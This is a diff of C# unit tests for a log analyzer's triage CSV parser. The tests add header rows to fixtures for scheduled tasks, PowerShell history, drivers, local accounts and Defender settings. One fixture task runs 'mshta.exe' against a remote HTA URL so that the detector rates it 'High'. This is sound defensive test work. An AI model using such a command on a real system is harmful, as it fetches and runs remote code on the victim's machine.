@@ -165,13 +165,13 @@ namespace LogAnalyzer.UI.Tests
 
         // ---------------------------------------------------------------- imported tables and registry files
 
-        private static async System.Threading.Tasks.Task<List<ParsedEvent>> Table(string name, params string[] rows)
+        private static async System.Threading.Tasks.Task<List<ParsedEvent>> Table(string name, string header, params string[] rows)
         {
             var dir = System.IO.Directory.CreateTempSubdirectory("x2triage").FullName;
             try
             {
                 var file = System.IO.Path.Combine(dir, name);
-                await System.IO.File.WriteAllLinesAsync(file, rows.Prepend("\"header\""));
+                await System.IO.File.WriteAllLinesAsync(file, rows.Prepend(header));
                 var list = new List<ParsedEvent>();
                 await foreach (var e in new LogAnalyzer.Infrastructure.Parsers.TriageCsvParser().ParseArtifactAsync(file, default)) list.Add(e);
                 return list;
@@ -182,13 +182,13 @@ namespace LogAnalyzer.UI.Tests
         [Fact]
         public async System.Threading.Tasks.Task A_table_row_gets_its_level_from_the_rules_and_not_from_words()
         {
-            var tasks = await Table("Audit_PC_ScheduledTasks.csv", @"OneDrive Update,\,Ready,%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe,ana",
+            var tasks = await Table("Audit_PC_ScheduledTasks.csv", "TaskName,TaskPath,State,Actions,RunAs", @"OneDrive Update,\,Ready,%localappdata%\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe,ana",
                 @"Teams,\,Ready,C:\Users\user\AppData\Local\Microsoft\Teams\Update.exe --processStart Teams.exe,ana", @"Raport,\,Ready,powershell.exe -File C:\Scripts\raport.ps1,ana",
                 @"rau,\,Ready,mshta.exe http://203.0.113.5/a.hta,ana");
             Assert.Equal(["Information", "Information", "Information", "High"], tasks.Select(e => e.Level));
-            var history = await Table("Audit_PC_PowerShellHistory.csv", "ana,Invoke-Command -ComputerName SRV01 { Get-Date }", "ana,whoami", "ana,Get-ChildItem .\\downloads");
+            var history = await Table("Audit_PC_PowerShellHistory.csv", "User,Command", "ana,Invoke-Command -ComputerName SRV01 { Get-Date }", "ana,whoami", "ana,Get-ChildItem .\\downloads");
             Assert.All(history, e => Assert.Equal("Information", e.Level));
-            var drivers = await Table("Audit_PC_KernelDrivers.csv", @"disk,Disk,Running,C:\Windows\System32\drivers\disk.sys");
+            var drivers = await Table("Audit_PC_KernelDrivers.csv", "Name,DisplayName,State,Path", @"disk,Disk,Running,C:\Windows\System32\drivers\disk.sys");
             Assert.Equal("Information", Assert.Single(drivers).Level);
             Assert.DoesNotContain("IsSigned", drivers[0].XmlData);
             Assert.Contains("nu este scris în fișier", drivers[0].Message);
@@ -197,13 +197,13 @@ namespace LogAnalyzer.UI.Tests
         [Fact]
         public async System.Threading.Tasks.Task A_local_user_is_not_an_administrator()
         {
-            var user = Assert.Single(await Table("Audit_PC_LocalUsers.csv", "ion,True,2026-11-01"));
+            var user = Assert.Single(await Table("Audit_PC_LocalUsers.csv", "Name,Enabled,LastLogon", "ion,True,2026-11-01"));
             Assert.DoesNotContain("Administrator Local", user.Message);
             Assert.Contains("Rol de administrator: nu este scris în fișier", user.Message);
             Assert.Equal("Information", user.Level);
-            var admin = Assert.Single(await Table("Audit_PC_LocalAdmins.csv", @"LAB-PC\ana,S-1-5-21-1-2-3-1104,Local"));
+            var admin = Assert.Single(await Table("Audit_PC_LocalAdmins.csv", "Name,SID,PrincipalSource", @"LAB-PC\ana,S-1-5-21-1-2-3-1104,Local"));
             Assert.Contains("grupului administratorilor", admin.Message);
-            var status = Assert.Single(await Table("Audit_PC_DefenderStatus.csv", "True,True,True"));
+            var status = Assert.Single(await Table("Audit_PC_Defender.csv", "Setting,Value", "ComputerStatus,True"));
             Assert.DoesNotContain("Excludere", status.Message);
         }
 
